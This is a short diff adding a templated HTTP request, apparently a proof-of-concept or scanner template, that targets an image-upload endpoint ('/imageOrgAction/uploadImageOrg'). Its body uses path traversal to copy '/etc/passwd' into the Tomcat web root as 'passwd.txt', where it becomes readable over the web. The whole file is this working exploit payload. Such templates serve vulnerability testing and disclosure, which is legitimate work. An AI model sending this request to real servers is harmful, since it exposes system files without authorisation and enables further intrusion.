@@ -1,0 +1,7 @@
+POST /imageOrgAction/uploadImageOrg HTTP/1.1
+Host: {{TARGET}}
+Cookie: JSESSIONID={{SESSION}}
+Content-Type: application/x-www-form-urlencoded
+Content-Length: {{auto}}
+
+data={"IMAGE_ORG":{"storage":"storage.image.signature","path":"../../../../../../etc/passwd","name":"../../../../../../usr/local/tomcat/webapps/ROOT/passwd.txt","vhrOrgId":1,"type":1,"groupType":1}}&isSecurity=0
